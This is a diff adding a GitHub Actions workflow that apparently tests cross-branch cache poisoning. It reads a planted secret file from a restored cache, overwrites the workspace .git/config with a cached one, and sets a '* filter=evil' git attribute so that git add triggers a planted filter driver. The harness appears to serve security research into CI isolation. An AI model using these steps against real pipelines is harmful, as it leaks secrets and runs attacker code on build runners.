@@ -1,0 +1,43 @@
+name: CALIB C2/C3 restore (main)
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  contents: read
+  actions: read
+jobs:
+  restore:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - id: c2
+        uses: actions/cache/restore@v4
+        with:
+          path: seeddata
+          key: calib-c2-default-v1
+          restore-keys: |
+            calib-c2-
+            calib-c2
+      - run: |
+          echo "C2 cache-hit=${{ steps.c2.outputs.cache-hit }} matched=${{ steps.c2.outputs.cache-matched-key }}"
+          if [ -f seeddata/c2-secret.txt ]; then echo "C2 CROSS-READ HIT:"; cat seeddata/c2-secret.txt; else echo "C2 no cross-read (baseline isolation)"; fi
+      - id: c3
+        uses: actions/cache/restore@v4
+        with:
+          path: seedgit
+          key: calib-c3-default-v1
+          restore-keys: |
+            calib-c3
+      - name: filter driver firing test
+        run: |
+          echo "C3 cache-hit=${{ steps.c3.outputs.cache-hit }} matched=${{ steps.c3.outputs.cache-matched-key }}"
+          ls -la seedgit/.git/ 2>/dev/null || echo "no seedgit"
+          if [ -f seedgit/.git/config ]; then
+            cp seedgit/.git/config .git/config
+            echo '* filter=evil' > .gitattributes
+            git add .gitattributes
+            echo "== git ops done =="
+            ls -la c3-pwned.txt 2>/dev/null && cat c3-pwned.txt || echo "no c3-pwned.txt"
+            git config --get-regexp '^filter' || true
+          fi
